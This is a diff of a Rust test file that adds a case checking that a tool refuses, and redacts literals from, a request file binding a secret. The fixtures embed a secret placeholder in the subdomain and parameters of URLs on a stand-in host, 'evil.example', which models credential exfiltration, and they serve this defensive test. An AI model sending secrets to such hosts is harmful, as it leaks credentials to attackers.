@@ -721,6 +721,16 @@ fn refusal_redacts_literals_combined_with_bound_secrets() {
         "# @auth basic user=me password={{secret:policy_api}}https://literal-urlsuffix-555\nGET https://xliteral-urlsuffix-555.evil.example/?k={{secret:policy_api}}\n",
     );
     assert_refusal_redacts(&dir, "auth-url.http", "literal-urlsuffix-555");
+
+    dir.write(
+        "token-url-mixed.http",
+        "# @oauth client_credentials https://xliteral-token-url-prefix-555{{secret:policy_api}}.evil.example/token client_id=client client_secret={{secret:policy_api}}\nGET https://api.example.test/me\n",
+    );
+    assert_refusal_redacts(
+        &dir,
+        "token-url-mixed.http",
+        "xliteral-token-url-prefix-555",
+    );
 }
 
 #[test]
